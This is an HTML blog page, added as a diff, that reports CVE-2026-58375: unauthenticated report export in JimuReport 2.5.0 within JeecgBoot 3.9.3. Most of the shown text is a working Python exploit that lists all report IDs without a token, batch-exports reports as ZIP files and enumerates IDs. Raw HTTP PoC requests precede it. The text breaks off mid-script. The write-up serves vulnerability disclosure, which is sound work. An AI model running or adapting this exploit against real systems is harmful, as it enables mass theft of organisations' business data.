@@ -1,0 +1,521 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>JimuReport未授权导出漏洞报告_CVE-2026-58375_2026-08-17 · 月笔记</title>
+<meta name="description" content="JimuReport 未授权报表导出漏洞（CVE-2026-58375）专项报告 1. 漏洞概述 项目 内容 --- --- 漏洞名称 JimuReport 自动化导出接口未授权访问 CVE 编号 CVE-2026-58375 风险等级 严重（Critical） 受影响组件 jimureport-spring-boot4-starter:…">
+<meta property="og:title" content="JimuReport未授权导出漏洞报告_CVE-2026-58375_2026-08-17 · 月笔记">
+<meta property="og:description" content="JimuReport 未授权报表导出漏洞（CVE-2026-58375）专项报告 1. 漏洞概述 项目 内容 --- --- 漏洞名称 JimuReport 自动化导出接口未授权访问 CVE 编号 CVE-2026-58375 风险等级 严重（Critical） 受影响组件 jimureport-spring-boot4-starter:…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/auv6pdsghtgyenut.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/auv6pdsghtgyenut.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=代码审计">代码审计</a>
+      <span>/</span><span class="crumb-current">代码审计 / 开源项目审计 / jeecg boot</span>
+    </nav>
+    <h1>JimuReport未授权导出漏洞报告_CVE-2026-58375_2026-08-17</h1>
+    <div class="article-meta">
+      <span>2026-08-17</span><span class="dot">·</span>
+      <span>1.4 万字</span><span class="dot">·</span>
+      <span>约 30 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/auv6pdsghtgyenut" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<h1 id="jimureport-未授权报表导出漏洞cve-2026-58375专项报告">JimuReport 未授权报表导出漏洞（CVE-2026-58375）专项报告<a class="anchor" href="#jimureport-未授权报表导出漏洞cve-2026-58375专项报告" aria-hidden="true">#</a></h1>
+<h2 id="1-漏洞概述">1. 漏洞概述<a class="anchor" href="#1-漏洞概述" aria-hidden="true">#</a></h2>
+<div class="table-wrap"><table><thead><tr><th>项目</th><th>内容</th></tr></thead><tbody><tr><td>漏洞名称</td><td>JimuReport 自动化导出接口未授权访问</td></tr><tr><td>CVE 编号</td><td>CVE-2026-58375</td></tr><tr><td>风险等级</td><td><strong>严重（Critical）</strong></td></tr><tr><td>受影响组件</td><td><code>jimureport-spring-boot4-starter:2.5.0</code>（JeecgBoot 3.9.3 内置）</td></tr><tr><td>受影响接口</td><td><code>POST /jmreport/auto/export</code>（另有 <code>/jmreport/excelQueryByTemplate</code>、<code>/jmreport/query/report/folder/template</code>、<code>/jmreport/verificationToken</code>、<code>/jmreport/img/**</code> 等免登录端点）</td></tr><tr><td>漏洞类型</td><td>未授权访问 / 认证绕过导致的数据泄露</td></tr><tr><td>危害</td><td>未认证攻击者可导出系统中任意报表（含报表 SQL 查询结果），造成业务数据泄露，并可能引发资源消耗、邮件滥用、文件写入等连锁风险</td></tr><tr><td>复现环境</td><td>JeecgBoot 3.9.3 / Spring Boot 4.1.0 / Java 17 / MySQL 5.7 / Redis</td></tr><tr><td>结论</td><td><strong>本地动态复现成立：全程无 token，成功下载真实报表 ZIP（内含 PDF）</strong></td></tr></tbody></table></div>
+<h2 id="2-漏洞原理">2. 漏洞原理<a class="anchor" href="#2-漏洞原理" aria-hidden="true">#</a></h2>
+<h3 id="21-鉴权链路的三个缺口">2.1 鉴权链路的三个缺口<a class="anchor" href="#21-鉴权链路的三个缺口" aria-hidden="true">#</a></h3>
+<ol><li><strong>JimuReport 自身免登录注解</strong>：<code>JimuReportAutoController</code> 的 <code>POST /jmreport/auto/export</code> 标注 <code>@JimuNoLoginRequired</code>（已通过 <code>javap -v</code> 反编译确认），<code>JimuReportTokenInterceptor.preHandle</code> 对带该注解的请求直接跳过 token 校验。</li><li><strong>Shiro 全量放行</strong>：<code>ShiroConfig.java</code> 将 <code>/jmreport/**</code> 配置为 <code>anon</code>，即框架层不做任何登录鉴权。</li><li><strong>该接口属于 API/自动化通道</strong>：设计上用于定时任务与第三方系统调用（控制器将 <code>exportFrom</code> 固定为 <code>api</code>，旧替代接口返回“该接口已停用，请使用 /jmreport/auto/export”），请求体模型 <code>JimuReportAutoExportVO</code> 虽设计了 <code>token</code> 字段，但未在入口校验。</li></ol>
+<h3 id="22-请求体模型反编译确认">2.2 请求体模型（反编译确认）<a class="anchor" href="#22-请求体模型反编译确认" aria-hidden="true">#</a></h3>
+<p><code>JimuReportAutoExportVO</code> 字段：<code>exportLogId</code>、<code>exportType</code>、<code>reportIds(List)</code>、<code>reportParams(List)</code>、<code>receiverEmail</code>、<code>exportFrom/fromId/fromName</code>、<code>batchNo</code>、<code>domain</code>、<code>token</code>、<code>fileSyncPath</code>、<code>fileSyncedPath</code>。</p>
+<p>内层 <code>JimuReportAutoExportVO$a</code> 字段：<code>id</code>（报表 ID）、<code>params(Map)</code>、<code>exportType</code>、<code>fileName</code>、<code>sheetId</code>。</p>
+<blockquote><p>注意：内层报表 ID 的 JSON 字段名是 <code>id</code>，不是 <code>reportId</code>；导出类型需在每一项内传 <code>exportType</code>（pdf/excel/word），否则 <code>exportMore</code> 不生成文件。</p></blockquote>
+<h3 id="23-服务端校验链反编译确认">2.3 服务端校验链（反编译确认）<a class="anchor" href="#23-服务端校验链反编译确认" aria-hidden="true">#</a></h3>
+<p><code>JimuReportAutoServiceImpl.autoExport</code> 依次校验：<code>reportParams/reportIds</code> 非空 → <code>receiverEmail/exportFrom</code> → <code>exportType</code>（默认 PDF）→ 插件域配置，<strong>全程不校验登录态</strong>。随后由 <code>IJmReportExportService.exportMore</code> 执行真实报表渲染：按报表模板执行 SQL 查询 → 生成 pdf/excel/word → 打包 ZIP 返回。</p>
+<h2 id="3-复现环境">3. 复现环境<a class="anchor" href="#3-复现环境" aria-hidden="true">#</a></h2>
+<p>本地已验证环境：</p>
+<div class="table-wrap"><table><thead><tr><th>组件</th><th>版本/配置</th></tr></thead><tbody><tr><td>JeecgBoot</td><td>3.9.3（<code>jeecg-system-start</code> 全量打包 jar）</td></tr><tr><td>Spring Boot</td><td>4.1.0</td></tr><tr><td>Java</td><td>17（<code>E:\java\jdk17</code>）</td></tr><tr><td>MySQL</td><td>5.7.26（phpStudy，库 <code>jeecgboot</code>，账号 <code>jeecgboot/moonlight</code>）</td></tr><tr><td>Redis</td><td>3.0.504（127.0.0.1:6379）</td></tr><tr><td>服务地址</td><td><code>http://127.0.0.1:8089/jeecg-boot</code></td></tr><tr><td>报表数据</td><td><code>jimu_report</code> 表 36 张报表（ID 为数字型，可枚举）</td></tr></tbody></table></div>
+<p>环境准备要点（已在本地完成，供复现者参考）：</p>
+<ol><li>导入 <code>jeecg-boot/db/jeecgboot-mysql-5.7.sql</code> 并授权 <code>jeecgboot</code> 账号（含 <code>SELECT ON performance_schema.*</code>，否则 Flyway 启动失败）；</li><li><code>jimu_report_export_log</code> 表补列 <code>export_from/from_id/err_msg</code>（jar 2.5.0 比基础 SQL 新）；</li><li><code>jimu_report_data_source</code> 中的数据源指向本机可用库与账号（原基础数据写死 root/root）；</li><li>导出输出目录可写（本地为 <code>F:/codeAudit/jmreport_export</code>，可在 <code>jeecg.jmreport.automate.export.download-path</code> 配置）。</li></ol>
+<h2 id="4-复现步骤">4. 复现步骤<a class="anchor" href="#4-复现步骤" aria-hidden="true">#</a></h2>
+<h3 id="报表id导出">报表ID导出<a class="anchor" href="#报表id导出" aria-hidden="true">#</a></h3>
+<p>直接访问接口，name参数为空表示全量导出</p>
+<figure class="code-block" data-lang="powershell"><figcaption><span class="code-lang">powershell</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-powershell">GET /jeecg-boot/jmreport/query/report/folder/template?name=&amp;pageNo=1&amp;pageSize=5</code></pre></figure>
+<h3 id="步骤一指纹确认未认证">步骤一：指纹确认（未认证）<a class="anchor" href="#步骤一指纹确认未认证" aria-hidden="true">#</a></h3>
+<p>直连后端（不要走前端 3100 端口，前端无此路由）：</p>
+<figure class="code-block" data-lang="http"><figcaption><span class="code-lang">http</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-http">POST /jeecg-boot/jmreport/auto/export
+Content-Type: application/json
+
+{}</code></pre></figure>
+<p>预期响应（无 token，返回业务层错误而非 401）：</p>
+<figure class="code-block" data-lang="json"><figcaption><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-json">{&quot;code&quot;:500,&quot;message&quot;:&quot;请选择需要导出的报表&quot;,&quot;result&quot;:null,&quot;success&quot;:false,&quot;timestamp&quot;:...}</code></pre></figure>
+<p>对照组（真正需要登录的接口）：</p>
+<figure class="code-block" data-lang="http"><figcaption><span class="code-lang">http</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-http">GET /jeecg-boot/sys/user/list?pageNo=1&amp;pageSize=1</code></pre></figure>
+<p>预期：<code>401</code>。两者对比即可证明 <code>auto/export</code> 未受登录保护。</p>
+<h3 id="步骤二构造导出请求核心-poc">步骤二：构造导出请求（核心 PoC）<a class="anchor" href="#步骤二构造导出请求核心-poc" aria-hidden="true">#</a></h3>
+<p>从数据库取得任一报表 ID（本地示例 <code>1110348597759606784</code>，报表名“测试报表0730”，SQL 查 <code>sys_log</code>）：</p>
+<figure class="code-block" data-lang="http"><figcaption><span class="code-lang">http</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-http">POST /jeecg-boot/jmreport/auto/export
+Content-Type: application/json
+
+{
+  &quot;reportParams&quot;: [
+    {
+      &quot;id&quot;: &quot;1110348597759606784&quot;,
+      &quot;params&quot;: {},
+      &quot;exportType&quot;: &quot;pdf&quot;
+    }
+  ],
+  &quot;exportType&quot;: &quot;pdf&quot;,
+  &quot;exportFrom&quot;: &quot;pc&quot;
+}</code></pre></figure>
+<p>预期响应：<code>HTTP 200</code>，响应体为 ZIP 文件（<code>PK\x03\x04</code> 开头），内含 <code>{batchNo}/1_{报表名}.pdf</code>。</p>
+<h3 id="步骤三保存并验证文件">步骤三：保存并验证文件<a class="anchor" href="#步骤三保存并验证文件" aria-hidden="true">#</a></h3>
+<p>将响应体保存为 zip 并解压，确认 PDF 可正常打开且包含报表查询数据（本地实例中 PDF 大小 28,640 字节，内容为 <code>sys_log</code> 按日统计）。</p>
+<h2 id="5-poc">5. Poc<a class="anchor" href="#5-poc" aria-hidden="true">#</a></h2>
+<h3 id="51-python">5.1 python<a class="anchor" href="#51-python" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="powershell"><figcaption><span class="code-lang">powershell</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-powershell">#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+&quot;&quot;&quot;
+test PoC - JimuReport 2.5.0 未授权报表导出 (JeecgBoot 3.9.3)
+
+漏洞链路:
+  1. ShiroConfig 将 /jmreport/** 配置为 anon, 框架层不做登录鉴权
+  2. JimuReportAutoController 的 POST /jmreport/auto/export 标注 @JimuNoLoginRequired
+  3. JimuReportTokenInterceptor 对该注解直接跳过 token 校验
+  =&gt; 未认证攻击者可导出系统中任意报表(含报表 SQL 查询结果), 响应为 ZIP
+
+报表 ID 获取(真实场景, 免登录):
+  GET /jmreport/query/report/folder/template?name=&amp;pageNo=1&amp;pageSize=100
+  -&gt; 返回全部报表模板(id + name), 无需枚举; ID 可能是 19 位雪花数字或 32 位 MD5
+
+仅限本地测试/授权环境使用, 严禁用于未授权目标。
+
+依赖: 仅 Python 3.6+ 标准库 (urllib / zipfile / json), 无需 pip install。
+
+用法:
+  # 1) 指纹确认: 无 token 请求空 JSON, 应返回业务错误(code=500)而非 401
+  python jmreport_auto_export_poc.py --check
+
+  # 2) 免登录拉取全部报表 ID 列表 (可保存为文件)
+  python jmreport_auto_export_poc.py --list-ids --ids-out ids.txt
+
+  # 3) 按 ID 列表批量导出 (ZIP 保存到 out-dir)
+  python jmreport_auto_export_poc.py --ids 928540173805338624,907480464532770816 --out-dir exported/
+  python jmreport_auto_export_poc.py --ids-file ids.txt --out-dir exported/
+
+  # 4) 单报表导出 + 解压验证
+  python jmreport_auto_export_poc.py -i 1110348597759606784 -o export.zip --extract-dir extracted/
+
+  # 5) 枚举报表 ID (仅对数字型雪花 ID 有意义, 谨慎使用)
+  python jmreport_auto_export_poc.py --enum-start 1 --enum-end 200 --out-dir enum/
+&quot;&quot;&quot;
+
+import argparse
+import io
+import json
+import os
+import posixpath
+import ssl
+import sys
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+import zipfile
+
+
+EP_EXPORT = &quot;/jmreport/auto/export&quot;
+EP_TEMPLATE = &quot;/jmreport/query/report/folder/template&quot;
+
+
+def _stdout_utf8():
+    &quot;&quot;&quot;Windows 控制台默认 GBK, 尽量以 UTF-8 输出, 避免中文乱码。&quot;&quot;&quot;
+    try:
+        sys.stdout.reconfigure(encoding=&quot;utf-8&quot;, errors=&quot;replace&quot;)
+    except Exception:
+        pass
+
+
+def http_request(url, data=None, timeout=120, insecure=False):
+    &quot;&quot;&quot;发送 HTTP 请求并返回 (status, headers, body_bytes)。
+
+    关键: body 始终按字节处理, 绝不经过文本/编码转换,
+    否则二进制 ZIP 会被替换成 0x3F(&#x27;?&#x27;) 而损坏 (见 test.zip 教训)。
+    &quot;&quot;&quot;
+    req = urllib.request.Request(url, data=data, method=&quot;POST&quot; if data is not None else &quot;GET&quot;)
+    req.add_header(&quot;User-Agent&quot;, &quot;test-poc&quot;)
+    if data is not None:
+        req.add_header(&quot;Content-Type&quot;, &quot;application/json;charset=UTF-8&quot;)
+    ctx = None
+    if insecure:
+        ctx = ssl._create_unverified_context()
+    try:
+        with urllib.request.urlopen(req, timeout=timeout, context=ctx) as resp:
+            return resp.status, dict(resp.headers), resp.read()
+    except urllib.error.HTTPError as e:
+        return e.code, dict(e.headers), e.read()
+    except urllib.error.URLError as e:
+        raise SystemExit(&quot;[!] 请求失败: %s&quot; % e.reason)
+
+
+def fingerprint(base, insecure=False):
+    &quot;&quot;&quot;指纹: 无 token 请求空 JSON, 应得到业务层错误而不是 401。&quot;&quot;&quot;
+    print(&quot;[*] 指纹: POST %s%s (无 token, 空 JSON)&quot; % (base, EP_EXPORT))
+    status, _, body = http_request(base + EP_EXPORT, b&quot;{}&quot;, timeout=20, insecure=insecure)
+    text = body.decode(&quot;utf-8&quot;, &quot;replace&quot;)
+    print(&quot;    响应: HTTP %d&quot; % status)
+    print(&quot;    body: %s&quot; % text[:200])
+
+    print(&quot;[*] 对照组: GET %s/sys/user/list (无 token, 正常需鉴权接口)&quot; % base)
+    cstatus, _, _ = http_request(base + &quot;/sys/user/list?pageNo=1&amp;pageSize=1&quot;,
+                                 timeout=20, insecure=insecure)
+    print(&quot;    响应: HTTP %d&quot; % cstatus)
+
+    vulnerable = status == 200 and &#x27;&quot;success&quot;:false&#x27; in text
+    control_ok = cstatus in (401, 403)
+    print(&quot;[*] 结论: %s&quot; % (&quot;存在未授权导出漏洞&quot; if vulnerable else &quot;目标表现不符合预期, 请人工确认&quot;))
+    if vulnerable and not control_ok:
+        print(&quot;    (注意: 对照组未返回 401, 可能部署了网关级统一鉴权, 该端点实际不可直接访问)&quot;)
+    return vulnerable
+
+
+def list_templates(base, insecure=False, page_size=100, ids_out=None):
+    &quot;&quot;&quot;免登录拉取全部报表模板 ID 列表 (GET /jmreport/query/report/folder/template)。&quot;&quot;&quot;
+    print(&quot;[*] 拉取模板列表: GET %s%s (无 token, name 为空匹配全部)&quot; % (base, EP_TEMPLATE))
+    page = 1
+    records = []
+    while True:
+        qs = urllib.parse.urlencode({&quot;name&quot;: &quot;&quot;, &quot;pageNo&quot;: page, &quot;pageSize&quot;: page_size})
+        status, _, data = http_request(base + EP_TEMPLATE + &quot;?&quot; + qs,
+                                       timeout=30, insecure=insecure)
+        if status != 200:
+            print(&quot;[!] HTTP %d, 接口不可用&quot; % status)
+            break
+        try:
+            j = json.loads(data.decode(&quot;utf-8&quot;, &quot;replace&quot;))
+        except Exception:
+            print(&quot;[!] 非 JSON 响应: %s&quot; % data[:200])
+            break
+        if not j.get(&quot;success&quot;) or j.get(&quot;code&quot;) != 200:
+            print(&quot;[!] 业务错误: %s&quot; % j.get(&quot;message&quot;))
+            break
+        result = j.get(&quot;result&quot;) or {}
+        recs = result.get(&quot;records&quot;) or []
+        records.extend(recs)
+        pages = result.get(&quot;pages&quot;) or 1
+        print(&quot;    第 %d 页: +%d 条 (total=%s)&quot; % (page, len(recs), result.get(&quot;total&quot;)))
+        if page &gt;= pages or not recs:
+            break
+        page += 1
+
+    print(&quot;\n[+] 共获取 %d 个报表模板:&quot; % len(records))
+    for r in records:
+        print(&quot;    %s  |  %s  |  code=%s&quot; % (r.get(&quot;id&quot;), r.get(&quot;name&quot;), r.get(&quot;code&quot;)))
+    if ids_out:
+        with open(ids_out, &quot;w&quot;, encoding=&quot;utf-8&quot;) as f:
+            for r in records:
+                f.write(str(r.get(&quot;id&quot;)) + &quot;\n&quot;)
+        print(&quot;[+] ID 列表已保存: %s (每行一个, 可配合 --ids-file 使用)&quot; % ids_out)
+    return records
+
+
+def build_payload(report_id, export_type):
+    return {
+        &quot;reportParams&quot;: [
+            {
+                &quot;id&quot;: str(report_id),          # 注意: 内层报表 ID 字段名是 id, 不是 reportId
+                &quot;params&quot;: {},
+                &quot;exportType&quot;: export_type,     # pdf / excel / word
+            }
+        ],
+        &quot;exportType&quot;: export_type,
+        &quot;exportFrom&quot;: &quot;pc&quot;,
+    }
+
+
+def export_report(base, report_id, export_type, out_path=None, extract_dir=None,
+                  insecure=False, timeout=180):
+    &quot;&quot;&quot;免登录导出报表, 响应体为 ZIP。返回 (ok, info_dict)。&quot;&quot;&quot;
+    payload = build_payload(report_id, export_type)
+    body = json.dumps(payload, ensure_ascii=False).encode(&quot;utf-8&quot;)
+    print(&quot;[*] 利用: POST %s%s (无 token, 报表ID=%s, 类型=%s)&quot;
+          % (base, EP_EXPORT, report_id, export_type))
+
+    status, headers, data = http_request(base + EP_EXPORT, body, timeout=timeout, insecure=insecure)
+    ctype = headers.get(&quot;Content-Type&quot;, &quot;&quot;)
+
+    # 业务错误(如报表ID不存在)会返回 JSON
+    if &quot;json&quot; in ctype or data[:1] == b&quot;{&quot;:
+        try:
+            j = json.loads(data.decode(&quot;utf-8&quot;, &quot;replace&quot;))
+            print(&quot;    响应: HTTP %d JSON: success=%s code=%s message=%s&quot;
+                  % (status, j.get(&quot;success&quot;), j.get(&quot;code&quot;), j.get(&quot;message&quot;)))
+        except Exception:
+            print(&quot;    响应: HTTP %d JSON(解析失败): %s&quot; % (status, data[:200]))
+        return False, {}
+
+    print(&quot;    响应: HTTP %d Content-Type=%s size=%d 头=%s&quot;
+          % (status, ctype, len(data), data[:4].hex()))
+
+    if not data.startswith(b&quot;PK\x03\x04&quot;):
+        print(&quot;[!] 响应不是 ZIP (缺少 PK\\x03\\x04 头), 可能被网关/代理拦截&quot;)
+        return False, {}
+
+    if out_path is None:
+        out_path = &quot;poc_%s_%s.zip&quot; % (export_type, report_id)
+    with open(out_path, &quot;wb&quot;) as f:
+        f.write(data)
+    print(&quot;    已保存: %s&quot; % out_path)
+
+    info = {&quot;zip_path&quot;: out_path, &quot;entries&quot;: [], &quot;pdf_path&quot;: None, &quot;pdf_size&quot;: 0}
+    try:
+        with zipfile.ZipFile(io.BytesIO(data)) as z:
+            for n in z.namelist():
+                info[&quot;entries&quot;].append(n)
+                if n.lower().endswith(&quot;.pdf&quot;):
+                    info[&quot;pdf_path&quot;] = n
+            print(&quot;    ZIP 条目:&quot;)
+            for n in info[&quot;entries&quot;]:
+                print(&quot;      - %s&quot; % n)
+            if info[&quot;pdf_path&quot;]:
+                pdf_bytes = z.read(info[&quot;pdf_path&quot;])
+                info[&quot;pdf_size&quot;] = len(pdf_bytes)
+                print(&quot;    PDF 校验: %s (%d 字节), 文件头=%s&quot;
+                      % (info[&quot;pdf_path&quot;], info[&quot;pdf_size&quot;], pdf_bytes[:5]))
+                if not pdf_bytes.startswith(b&quot;%PDF&quot;):
+                    print(&quot;[!] 条目不是合法 PDF&quot;)
+    except zipfile.BadZipFile as e:
+        print(&quot;[!] ZIP 解析失败: %s&quot; % e)
+        return False, info
+
+    if extract_dir:
+        os.makedirs(extract_dir, exist_ok=True)
+        with zipfile.ZipFile(io.BytesIO(data)) as z:
+            for n in z.namelist():
+                safe = posixpath.normpath(n.replace(&quot;\\&quot;, &quot;/&quot;))
+                if safe.startswith(&quot;..&quot;) or safe.startswith(&quot;/&quot;) or &quot;..&quot; in safe.split(&quot;/&quot;):
+                    print(&quot;[!] 跳过不安全条目: %s&quot; % n)
+                    continue
+                target = os.path.join(extract_dir, *safe.split(&quot;/&quot;))
+                os.makedirs(os.path.dirname(target), exist_ok=True)
+                with open(target, &quot;wb&quot;) as f:
+                    f.write(z.read(n))
+        print(&quot;    已解压至: %s&quot; % extract_dir)
+    return True, info
+
+
+def batch_export(base, ids, export_type, out_dir, extract_dir=None,
+                 insecure=False, timeout=120, sleep=0.2):
+    &quot;&quot;&quot;按 ID 列表批量导出, 每个 ID 保存为 &lt;out_dir&gt;/&lt;id&gt;.zip。&quot;&quot;&quot;
+    os.makedirs(out_dir, exist_ok=True)
+    results = []
+    for rid in ids:
+        rid = str(rid).strip()
+        if not rid or rid.startswith(&quot;#&quot;):
+            continue
+        out = os.path.join(out_dir, &quot;%s.zip&quot; % rid)
+        ok, info = export_report(base, rid, export_type, out_path=out,
+                                 extract_dir=extract_dir, insecure=insecure, timeout=timeout)
+        results.append((rid, ok, (info or {}).get(&quot;pdf_path&quot;)))
+        time.sleep(sleep)
+    ok_count = sum(1 for _, ok, _ in results if ok)
+    print(&quot;\n[+] 批量导出完成: 成功 %d/%d&quot; % (ok_count, len(results)))
+    for rid, ok, pdf in results:
+        print(&quot;    %s -&gt; %s  %s&quot; % (rid, &quot;OK&quot; if ok else &quot;FAIL&quot;, pdf or &quot;&quot;))
+    return ok_count
+
+
+def enum_ids(base, start, end, export_type, out_dir, insecure=False, sleep=0.3):
+    &quot;&quot;&quot;枚举数字型报表 ID (仅限授权测试, 注意频率与范围)。&quot;&quot;&quot;
+    os.makedirs(out_dir, exist_ok=True)
+    found = []
+    for rid in range(start, end + 1):
+        out = os.path.join(out_dir, &quot;id_%s.zip&quot; % rid)
+        ok, info = export_report(base, rid, export_type, out_path=out,
+                                 insecure=insecure, timeout=60)
+        if ok:
+            found.append((rid, info[&quot;pdf_path&quot;]))
+        time.sleep(sleep)
+    print(&quot;\n[+] 枚举完成, 成功 %d 个:&quot; % len(found))
+    for rid, pdf in found:
+        print(&quot;    ID=%s -&gt; %s&quot; % (rid, pdf))
+
+
+def load_ids(args):
+    &quot;&quot;&quot;从 --ids 或 --ids-file 读取 ID 列表。&quot;&quot;&quot;
+    if args.ids:
+        return [x.strip() for x in args.ids.split(&quot;,&quot;) if x.strip()]
+    if args.ids_file:
+        with open(args.ids_file, &quot;r&quot;, encoding=&quot;utf-8&quot;) as f:
+            return [ln.strip() for ln in f
+                    if ln.strip() and not ln.strip().startswith(&quot;#&quot;)]
+    return None
+
+
+def main():
+    _stdout_utf8()
+    ap = argparse.ArgumentParser(
+        description=&quot;test JimuReport 2.5.0 未授权报表导出 PoC (仅限授权测试)&quot;)
+    ap.add_argument(&quot;-u&quot;, &quot;--url&quot;, default=&quot;http://127.0.0.1:8080/jeecg-boot&quot;,
+                    help=&quot;JeecgBoot 后端地址, 默认 http://127.0.0.1:8080/jeecg-boot&quot;)
+    ap.add_argument(&quot;--check&quot;, action=&quot;store_true&quot;, help=&quot;仅做未授权指纹检测&quot;)
+    ap.add_argument(&quot;--list-ids&quot;, action=&quot;store_true&quot;,
+                    help=&quot;免登录拉取全部报表模板 ID 列表 (GET /jmreport/query/report/folder/template)&quot;)
+    ap.add_argument(&quot;--ids&quot;, default=None, help=&quot;逗号分隔的报表 ID 列表, 批量导出&quot;)
+    ap.add_argument(&quot;--ids-file&quot;, default=None, help=&quot;从文件读取 ID 列表(每行一个), 批量导出&quot;)
+    ap.add_argument(&quot;--ids-out&quot;, default=None,
+                    help=&quot;--list-ids 时把 ID 列表保存到该文件(每行一个)&quot;)
+    ap.add_argument(&quot;-i&quot;, &quot;--id&quot;, default=&quot;1110348597759606784&quot;,
+                    help=&quot;单个报表 ID (内层字段名为 id, 默认 1110348597759606784)&quot;)
+    ap.add_argument(&quot;-t&quot;, &quot;--type&quot;, default=&quot;pdf&quot;, choices=[&quot;pdf&quot;, &quot;excel&quot;, &quot;word&quot;],
+                    help=&quot;导出类型, 默认 pdf&quot;)
+    ap.add_argument(&quot;-o&quot;, &quot;--out&quot;, default=None, help=&quot;单个导出 ZIP 保存路径, 默认自动命名&quot;)
+    ap.add_argument(&quot;--extract-dir&quot;, default=None, help=&quot;将 ZIP 解压到该目录验证&quot;)
+    ap.add_argument(&quot;--out-dir&quot;, default=&quot;poc_output&quot;,
